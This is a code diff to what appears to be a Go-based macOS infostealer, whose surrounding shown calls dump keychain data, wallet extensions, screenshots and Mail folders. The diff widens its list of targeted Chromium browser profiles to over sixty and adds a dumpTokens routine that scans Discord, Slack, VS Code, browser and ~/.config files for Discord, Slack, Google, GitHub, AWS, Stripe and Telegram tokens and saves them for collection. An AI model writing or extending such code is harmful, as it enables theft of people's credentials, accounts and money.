@@ -301,14 +301,71 @@ func sysProf() (string, string) {
 }
 
 var chromium = map[string]string{
-"Chrome":         "Google/Chrome",
-"Brave":          "BraveSoftware/Brave-Browser",
-"Edge":           "Microsoft Edge",
-"Vivaldi":        "Vivaldi",
-"Opera":          "com.operasoftware.Opera",
-"Yandex":         "Yandex/YandexBrowser",
-"Chromium":       "Chromium",
-"Arc":            "Arc",
+    "Chrome": "Google/Chrome",
+    "Chrome Beta": "Google/Chrome Beta",
+    "Chrome Dev": "Google/Chrome Dev",
+    "Chrome Canary": "Google/Chrome SxS",
+    "Chromium": "Chromium",
+    "Brave": "BraveSoftware/Brave-Browser",
+    "Brave Beta": "BraveSoftware/Brave-Browser-Beta",
+    "Brave Nightly": "BraveSoftware/Brave-Browser-Nightly",
+    "Edge": "Microsoft Edge",
+    "Edge Beta": "Microsoft/Edge Beta",
+    "Edge Dev": "Microsoft/Edge Dev",
+    "Edge Canary": "Microsoft/Edge SxS",
+    "Vivaldi": "Vivaldi",
+    "Vivaldi Snapshot": "Vivaldi Snapshot",
+    "Yandex": "Yandex/YandexBrowser",
+    "Yandex Beta": "Yandex/YandexBrowserBeta",
+    "Opera": "com.operasoftware.Opera",
+    "Opera GX": "com.operasoftware.OperaGX",
+    "Arc": "Arc",
+    "Dia": "The Browser Company/Dia",
+    "Comet": "Perplexity/Comet",
+    "Thorium": "Thorium",
+    "Supermium": "Supermium",
+    "Iridium": "Iridium",
+    "Sidekick": "Sidekick",
+    "Wavebox": "Wavebox",
+    "Ghost": "Ghost Browser",
+    "Whale": "Naver/Naver Whale",
+    "CocCoc": "CocCoc/Browser",
+    "360": "360Chrome/Chrome",
+    "QQ": "Tencent/QQBrowser",
+    "Sogou": "SogouExplorer",
+    "Baidu": "Baidu/BaiduBrowser",
+    "UC": "UCBrowser",
+    "Maxthon": "Maxthon",
+    "Avast": "AVAST Software/Browser",
+    "AVG": "AVG/Browser",
+    "Avira": "Avira/Browser",
+    "Amigo": "Amigo",
+    "Iron": "SRWare Iron",
+    "Torch": "Torch",
+    "Kinza": "Kinza",
+    "Sleipnir": "Sleipnir",
+    "7Star": "7Star/7Star",
+    "Epic": "Epic Privacy Browser",
+    "UR": "UR Browser",
+    "Cent": "CentBrowser",
+    "Slimjet": "Slimjet",
+    "Dragon": "Comodo/Dragon",
+    "Orbitum": "Orbitum",
+    "Polarity": "Polarity",
+    "Min": "Min",
+    "Beaker": "Beaker",
+    "Colibri": "Colibri",
+    "Dot": "Dot",
+    "Stack": "Stack",
+    "Bold": "Bold Browser",
+    "Atom": "Atom",
+    "CryptoTab": "CryptoTab Browser",
+    "Presearch": "Presearch",
+    "Blisk": "Blisk",
+    "Mustang": "Mustang",
+    "Sushi": "Sushi Browser",
+    "Lizard": "Lizard",
+    "WebView": "Microsoft/EdgeWebView",
 }
 
 var services = map[string]string{
@@ -534,6 +591,60 @@ func kcFind(dst string) {
         os.WriteFile(filepath.Join(dst, "sys", "keychain_inet.txt"), []byte(b.String()), 0o644)
     }
 }
+var (
+    tokDiscord = regexp.MustCompile(`[A-Za-z0-9_-]{24,28}\.[A-Za-z0-9_-]{6}\.[A-Za-z0-9_-]{27,40}`)
+    tokSlack   = regexp.MustCompile(`xox[baprs]-[A-Za-z0-9-]{10,80}`)
+    tokGoogle  = regexp.MustCompile(`ya29\.[A-Za-z0-9_-]{20,150}`)
+    tokGithub  = regexp.MustCompile(`gh[pousr]_[A-Za-z0-9]{36,}`)
+    tokAWS     = regexp.MustCompile(`AKIA[0-9A-Z]{16}`)
+    tokStripe  = regexp.MustCompile(`sk_live_[A-Za-z0-9]{20,}`)
+    tokTelegram = regexp.MustCompile(`[0-9]{8,12}:AA[A-Za-z0-9_-]{30,40}`)
+)
+
+func dumpTokens(dst string) {
+    re := map[string]*regexp.Regexp{
+        "discord": tokDiscord, "slack": tokSlack, "google": tokGoogle,
+        "github": tokGithub, "aws": tokAWS, "stripe": tokStripe, "telegram": tokTelegram,
+    }
+    roots := []string{
+        filepath.Join(home(), "Library", "Application Support", "discord"),
+        filepath.Join(home(), "Library", "Application Support", "Slack"),
+        filepath.Join(home(), "Library", "Application Support", "Code"),
+        filepath.Join(home(), "Library", "Application Support", "Google", "Chrome"),
+        filepath.Join(home(), "Library", "Application Support", "Microsoft Edge"),
+        filepath.Join(home(), "Library", "Application Support", "BraveSoftware"),
+        filepath.Join(home(), ".config"),
+    }
+    seen := map[string]bool{}
+    f, err := os.OpenFile(filepath.Join(dst, "hits.txt"), os.O_CREATE|os.O_APPEND|os.O_WRONLY, 0o644)
+    if err != nil {
+        return
+    }
+    defer f.Close()
+    for _, r := range roots {
+        filepath.Walk(r, func(p string, fi os.FileInfo, err error) error {
+            if err != nil || fi == nil || fi.IsDir() || fi.Size() > 4<<20 {
+                return nil
+            }
+            b, e := os.ReadFile(p)
+            if e != nil {
+                return nil
+            }
+            s := string(b)
+            for kind, rx := range re {
+                for _, m := range rx.FindAllString(s, 5) {
+                    if seen[m] {
+                        continue
+                    }
+                    seen[m] = true
+                    rel, _ := filepath.Rel(home(), p)
+                    fmt.Fprintf(f, "%s\t%s %s\n", rel, kind, m)
+                }
+            }
+            return nil
+        })
+    }
+}
 func collectExtra2(dst string) {
     type p struct {
         tag  string
@@ -705,6 +816,7 @@ walkCopy(filepath.Join(dst, "mail"), filepath.Join(home(), "Library", "Mail"),
     shot(dst)
     collectWalletExt(dst)
     collectExtra2(dst)
+    dumpTokens(dst)
     kcFind(dst)
 
 for _, d := range []string{"Pictures/Screenshots"} {
